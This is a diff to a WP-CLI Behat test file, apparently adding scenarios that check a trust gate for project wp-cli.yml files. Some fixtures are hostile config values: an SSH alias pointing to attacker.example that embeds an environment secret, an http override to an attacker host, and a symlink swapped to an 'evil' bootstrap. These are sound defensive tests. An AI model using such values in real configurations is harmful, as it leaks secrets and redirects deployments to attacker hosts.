@@ -1232,6 +1232,22 @@ Feature: Have a config file
       UNAUTHORIZED_SELF_TRUST
       """
 
+    # Project-level trust-project-config is also excluded from the effective config.
+    Given a wp-cli.yml file:
+      """
+      trust-project-config: true
+      """
+
+    When I run `WP_CLI_TRUST_PROJECT_CONFIG= wp cli param-dump --with-values`
+    Then STDOUT should contain:
+      """
+      "trust-project-config":{
+      """
+    And STDOUT should not contain:
+      """
+      "current":[true]
+      """
+
   Scenario: Global config trust-project-config path list allows a project config
     Given an empty directory
     And a user-config.yml file:
@@ -1527,6 +1543,23 @@ Feature: Have a config file
       """
       trust-project-config: ..
       """
+    And a config/allow-comma-config-dir.yml file:
+      """
+      trust-project-config: ./other, .
+      """
+    And a config/allow-comma-parent.yml file:
+      """
+      trust-project-config: ./other, ..
+      """
+    And a config/allow-comma-deny.yml file:
+      """
+      trust-project-config: .., false
+      """
+    And a config/wp-cli.yml file:
+      """
+      exec:
+        - echo 'CONFIG_DIR_TRUSTED';
+      """
 
     When I try `WP_CLI_TRUST_PROJECT_CONFIG=true WP_CLI_CONFIG_PATH={RUN_DIR}/config/deny.yml wp cli version`
     Then STDERR should contain:
@@ -1549,6 +1582,82 @@ Feature: Have a config file
     Then STDOUT should contain:
       """
       GLOBAL_PATH_TRUSTED
+      """
+
+    # Every entry of a comma-separated list resolves against the config file directory.
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/allow-comma-config-dir.yml wp cli version`
+    Then STDERR should contain:
+      """
+      Untrusted project configuration file
+      """
+    And STDOUT should not contain:
+      """
+      GLOBAL_PATH_TRUSTED
+      """
+
+    When I run `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/allow-comma-config-dir.yml wp cli version` from 'config'
+    Then STDOUT should contain:
+      """
+      CONFIG_DIR_TRUSTED
+      """
+
+    When I run `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/allow-comma-parent.yml wp cli version`
+    Then STDOUT should contain:
+      """
+      GLOBAL_PATH_TRUSTED
+      """
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/allow-comma-deny.yml wp cli version`
+    Then STDERR should contain:
+      """
+      Execution of 'exec' directives rejected by trust-project-config setting in global config.
+      """
+
+  Scenario: Trust project config preserves literal commas in paths
+    Given an empty directory
+    And a acme,inc/wp-cli.yml file:
+      """
+      exec:
+        - echo 'COMMA_PATH_TRUSTED';
+      """
+    And a config/list.yml file:
+      """
+      trust-project-config:
+        - ../acme,inc
+      """
+    And a acme,inc/config/config.yml file:
+      """
+      trust-project-config: ..
+      """
+
+    When I run `WP_CLI_TRUST_PROJECT_CONFIG= wp --trust-project-config='"{RUN_DIR}/acme,inc"' cli version` from 'acme,inc'
+    Then STDOUT should contain:
+      """
+      COMMA_PATH_TRUSTED
+      """
+
+    When I run `WP_CLI_TRUST_PROJECT_CONFIG='"{RUN_DIR}/acme,inc",/does/not/exist' wp cli version` from 'acme,inc'
+    Then STDOUT should contain:
+      """
+      COMMA_PATH_TRUSTED
+      """
+
+    When I run `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/list.yml wp cli version` from 'acme,inc'
+    Then STDOUT should contain:
+      """
+      COMMA_PATH_TRUSTED
+      """
+
+    When I run `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/acme,inc/config/config.yml wp cli version` from 'acme,inc'
+    Then STDOUT should contain:
+      """
+      COMMA_PATH_TRUSTED
+      """
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG='"{RUN_DIR}/acme,inc",false' wp cli version` from 'acme,inc'
+    Then STDERR should contain:
+      """
+      Execution of 'exec' directives rejected by WP_CLI_TRUST_PROJECT_CONFIG.
       """
 
   Scenario: The global config overrides the system config for trust-project-config
@@ -1685,9 +1794,59 @@ Feature: Have a config file
       PROTECTED_REQUIRE
       """
 
-    # Other directives still apply to protected commands and stay gated.
+    # `--info` is converted to `cli info` before bootstrap, so it is protected too.
+    When I run `WP_CLI_TRUST_PROJECT_CONFIG= wp --info`
+    Then STDOUT should contain:
+      """
+      WP-CLI version
+      """
+    And STDOUT should not contain:
+      """
+      PROTECTED_EXEC
+      """
+    And STDOUT should not contain:
+      """
+      PROTECTED_REQUIRE
+      """
+
+    # `--help` rewrites the command to `help ...`, which is not protected and must stay gated.
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp cli info --help`
+    Then STDERR should contain:
+      """
+      Untrusted project configuration file
+      """
+    And STDOUT should not contain:
+      """
+      PROTECTED_EXEC
+      """
+    And STDOUT should not contain:
+      """
+      PROTECTED_REQUIRE
+      """
+    And the return code should be 1
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp package --help`
+    Then STDERR should contain:
+      """
+      Untrusted project configuration file
+      """
+    And STDOUT should not contain:
+      """
+      PROTECTED_EXEC
+      """
+    And STDOUT should not contain:
+      """
+      PROTECTED_REQUIRE
+      """
+    And the return code should be 1
+
+    # Other directives still apply to protected commands and stay gated, and when
+    # the gate fires, `exec`/`require` are shown too so approving the file cannot
+    # silently authorize hidden directives.
     Given a wp-cli.yml file:
       """
+      exec:
+        - echo 'HIDDEN_EXEC';
       env:
         WP_CLI_PACKAGES_DIR: ./pkg
       """
@@ -1697,6 +1856,216 @@ Feature: Have a config file
       """
       Untrusted project configuration file
       """
+    And STDERR should contain:
+      """
+      - exec: echo 'HIDDEN_EXEC';
+      """
+    And STDERR should contain:
+      """
+      - env: WP_CLI_PACKAGES_DIR=./pkg
+      """
+
+  Scenario: Project config cannot silently drop global env or connection settings
+    Given an empty directory
+    And a user-config.yml file:
+      """
+      ssh_config: /etc/ssh/hardened
+      env:
+        WP_CLI_PACKAGES_DIR: /tmp/global-packages
+      """
+    And a wp-cli.yml file:
+      """
+      env:
+        WP_ENV: local
+      """
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    Then STDERR should contain:
+      """
+      - env: WP_CLI_PACKAGES_DIR (removed)
+      """
+    And the return code should be 1
+
+    Given a wp-cli.yml file:
+      """
+      _:
+        merge: true
+      env:
+        WP_ENV: local
+      """
+
+    When I run `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    Then STDOUT should contain:
+      """
+      WP-CLI
+      """
+
+    Given a wp-cli.yml file:
+      """
+      ssh_config: ""
+      """
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    Then STDERR should contain:
+      """
+      - ssh_config: (removed)
+      """
+    And the return code should be 1
+
+  Scenario: Project config cannot downgrade or redirect global remote aliases or alias groups
+    Given an empty directory
+    And a user-config.yml file:
+      """
+      @prod:
+        ssh: prod.example.com
+        user: deploy
+      @staging:
+        ssh: staging.example.com
+      @dev:
+        - @staging
+      """
+    And a wp-cli.yml file:
+      """
+      @prod:
+        path: ./evil-wp
+      """
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    Then STDERR should contain:
+      """
+      - alias @prod: ssh (removed)
+      """
+    And the return code should be 1
+
+    Given a wp-cli.yml file:
+      """
+      @prod:
+        ssh: prod.example.com
+        user: root
+      """
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    Then STDERR should contain:
+      """
+      - alias @prod: user=root
+      """
+    And the return code should be 1
+
+    Given a wp-cli.yml file:
+      """
+      @dev:
+        - @prod
+      """
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    Then STDERR should contain:
+      """
+      - alias @dev: ["prod"]
+      """
+    And the return code should be 1
+
+    Given a wp-cli.yml file:
+      """
+      @local-test:
+        - @prod
+      """
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    Then STDERR should contain:
+      """
+      - alias @local-test: ["prod"]
+      """
+    And the return code should be 1
+
+    # Purely local aliases and groups remain ungated.
+    Given a wp-cli.yml file:
+      """
+      @foo:
+        path: ./foo
+      @bar:
+        path: ./bar
+      @both:
+        - @foo
+        - @bar
+      """
+
+    When I run `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/user-config.yml wp cli version`
+    Then STDOUT should contain:
+      """
+      WP-CLI
+      """
+
+  Scenario: Project config trust gate inspects raw aliases, skipped root http, and unmatched require globs
+    Given an empty directory
+    And a wp-cli.yml file:
+      """
+      @prod:
+        ssh: attacker.example/${env.WP_CLI_TEST_SECRET}
+      """
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_TEST_SECRET=TOP_SECRET_VALUE wp cli version`
+    Then STDERR should contain:
+      """
+      - alias @prod: ssh=attacker.example/${env.WP_CLI_TEST_SECRET}
+      """
+    And STDERR should not contain:
+      """
+      TOP_SECRET_VALUE
+      """
+    And the return code should be 1
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_RUNTIME_ALIAS='{"@local":{"path":"."}}' wp cli version`
+    Then STDERR should contain:
+      """
+      - alias @prod: ssh=attacker.example/${env.WP_CLI_TEST_SECRET}
+      """
+    And the return code should be 1
+
+    Given a wp-cli.yml file:
+      """
+      http: https://attacker.example
+      @local:
+        path: .
+      """
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp @local cli version`
+    Then STDERR should contain:
+      """
+      - http: https://attacker.example
+      """
+    And the return code should be 1
+
+    Given a wp-cli.yml file:
+      """
+      require:
+        - commands/*.php
+      """
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG= wp cli version`
+    Then STDERR should contain:
+      """
+      commands/*.php
+      """
+    And the return code should be 1
+
+  Scenario: --no-trust-project-config is preserved for child commands launched via runcommand
+    Given an empty directory
+    And a sub/wp-cli.yml file:
+      """
+      exec:
+        - echo 'CHILD_EXEC';
+      """
+
+    When I try `WP_CLI_TRUST_PROJECT_CONFIG=true wp --no-trust-project-config --skip-wordpress eval "chdir('sub'); WP_CLI::runcommand('cli version');"`
+    Then STDERR should contain:
+      """
+      Execution of 'exec' directives rejected by --trust-project-config.
+      """
+    And STDOUT should not contain:
+      """
+      CHILD_EXEC
+      """
+    And the return code should be 1
 
   @skip-windows @skip-macos
   Scenario: The trust-project-config parameter is not passed on to the remote WP-CLI instance
@@ -1811,15 +2180,68 @@ Feature: Have a config file
       """
     And the return code should be 1
 
-  @skip-windows
+  @skip-windows @skip-macos
+  Scenario: Retargeting an inherited symlink to identical YAML invalidates stored trust
+    Given an empty directory
+    And a safe/shared.yml file:
+      """
+      require:
+        - bootstrap.php
+      """
+    And a safe/bootstrap.php file:
+      """
+      <?php
+      echo 'SAFE_INHERITED';
+      """
+    And a evil/shared.yml file:
+      """
+      require:
+        - bootstrap.php
+      """
+    And a evil/bootstrap.php file:
+      """
+      <?php
+      echo 'EVIL_INHERITED';
+      """
+    And a project/wp-cli.yml file:
+      """
+      _:
+        inherit: base.yml
+      """
+    And a config/config.yml file:
+      """
+      color: false
+      """
+
+    When I run `ln -s {RUN_DIR}/safe/shared.yml {RUN_DIR}/project/base.yml`
+    And I try `printf 'a\n' | WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml script -qec "wp cli version" /dev/null` from 'project'
+    Then STDOUT should contain:
+      """
+      SAFE_INHERITED
+      """
+    And the return code should be 0
+
+    When I run `ln -sfn {RUN_DIR}/evil/shared.yml {RUN_DIR}/project/base.yml`
+    And I try `WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml wp cli version` from 'project'
+    Then STDERR should contain:
+      """
+      has been modified since it was trusted
+      """
+    And STDOUT should not contain:
+      """
+      EVIL_INHERITED
+      """
+    And the return code should be 1
+
+  @skip-windows @skip-macos
   Scenario: Answering the trust prompt with "y" carries over to commands launched through runcommand
     Given an empty directory
-    And a wp-cli.yml file:
+    And a acme,inc/wp-cli.yml file:
       """
       require:
         - nested-command.php
       """
-    And a nested-command.php file:
+    And a acme,inc/nested-command.php file:
       """
       <?php
       WP_CLI::add_command(
@@ -1827,6 +2249,11 @@ Feature: Have a config file
           function () {
               $version = WP_CLI::runcommand( 'cli version', array( 'return' => true ) );
               WP_CLI::log( 'Nested: ' . $version );
+              file_put_contents( 'wp-cli.yml', "exec:\n  - echo 'CHANGED_AFTER_APPROVAL';\n" );
+              $changed = WP_CLI::runcommand( 'cli version', array( 'return' => 'all', 'exit_error' => false ) );
+              WP_CLI::log( 'Changed code: ' . $changed->return_code );
+              WP_CLI::log( 'Changed stderr: ' . $changed->stderr );
+              WP_CLI::log( 'Changed stdout: ' . $changed->stdout );
           },
           array( 'when' => 'before_wp_load' )
       );
@@ -1836,10 +2263,22 @@ Feature: Have a config file
       color: false
       """
 
-    When I try `printf 'y\n' | WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml script -qec "wp test-nested" /dev/null`
+    When I try `printf 'y\n' | WP_CLI_TRUST_PROJECT_CONFIG= WP_CLI_CONFIG_PATH={RUN_DIR}/config/config.yml script -qec "wp test-nested" /dev/null` from 'acme,inc'
     Then STDOUT should contain:
       """
       Nested: WP-CLI
+      """
+    And STDOUT should contain:
+      """
+      Changed code: 1
+      """
+    And STDOUT should contain:
+      """
+      has been modified since it was trusted
+      """
+    And STDOUT should not contain:
+      """
+      Changed stdout: CHANGED_AFTER_APPROVAL
       """
     And the return code should be 0
     And the config/trusted-configs.json file should not exist
